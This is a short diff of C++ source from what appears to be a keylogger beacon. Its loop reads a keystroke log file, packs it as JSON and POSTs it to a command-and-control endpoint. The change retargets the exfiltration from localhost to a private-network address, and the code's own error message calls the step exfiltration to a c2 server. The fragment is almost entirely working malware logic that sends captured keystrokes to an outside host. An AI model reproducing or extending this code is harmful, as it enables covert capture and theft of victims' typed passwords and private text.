@@ -99,7 +99,7 @@ void beaconLoop() {
             std::this_thread::sleep_for(std::chrono::milliseconds(100));
         }
         std::string payloadToSend = txt2json(L"C:\\Users\\Public\\kb_log.txt");
-        bool rv = SendJsonPost(L"127.0.0.1", 5000, L"/result", payloadToSend);
+        bool rv = SendJsonPost(L"172.16.44.141", 5000, L"/result", payloadToSend);
         if (!rv) {
             std::cerr << "Failed to exfiltrate json data to c2 server endpoint /result" << std::endl;
         }
